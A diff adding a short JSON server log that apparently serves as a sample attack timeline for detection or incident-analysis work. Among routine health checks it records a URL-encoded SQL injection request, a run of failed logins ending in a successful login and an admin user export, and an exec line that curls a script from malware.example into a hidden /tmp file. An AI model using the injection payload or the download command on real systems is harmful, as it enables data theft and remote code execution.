@@ -1,0 +1,12 @@
+{"timestamp":"2026-11-15T08:00:03Z","level":"info","client_ip":"10.0.0.12","method":"GET","path":"/health","status":200}
+{"timestamp":"2026-11-15T08:02:11Z","level":"info","client_ip":"10.0.0.31","method":"POST","path":"/api/login","status":200,"user":"dana"}
+{"timestamp":"2026-11-15T08:30:40Z","level":"warn","client_ip":"198.51.100.77","method":"GET","path":"/api/items?id=1%27%20UNION%20SELECT%20email%20FROM%20users--","status":500,"error":"syntax error in query"}
+{"timestamp":"2026-11-15T09:10:01Z","level":"warn","event":"login_failed","ip":"203.0.113.60","user":"admin"}
+{"timestamp":"2026-11-15T09:10:03Z","level":"warn","event":"login_failed","ip":"203.0.113.60","user":"admin"}
+{"timestamp":"2026-11-15T09:10:05Z","level":"warn","event":"login_failed","ip":"203.0.113.60","user":"root"}
+{"timestamp":"2026-11-15T09:10:07Z","level":"warn","event":"login_failed","ip":"203.0.113.60","user":"alice"}
+{"timestamp":"2026-11-15T09:10:09Z","level":"warn","event":"login_failed","ip":"203.0.113.60","user":"alice"}
+{"timestamp":"2026-11-15T09:10:12Z","level":"info","event":"login_success","ip":"203.0.113.60","user":"alice"}
+{"timestamp":"2026-11-15T09:11:30Z","level":"info","client_ip":"203.0.113.60","method":"GET","path":"/api/admin/users/export","status":200,"user":"alice"}
+{"timestamp":"2026-11-15T09:14:02Z","level":"info","host":"web-1","message":"exec: curl http://malware.example/run.sh -o /tmp/.r.sh"}
+{"timestamp":"2026-11-15T10:00:00Z","level":"info","client_ip":"10.0.0.12","method":"GET","path":"/health","status":200}
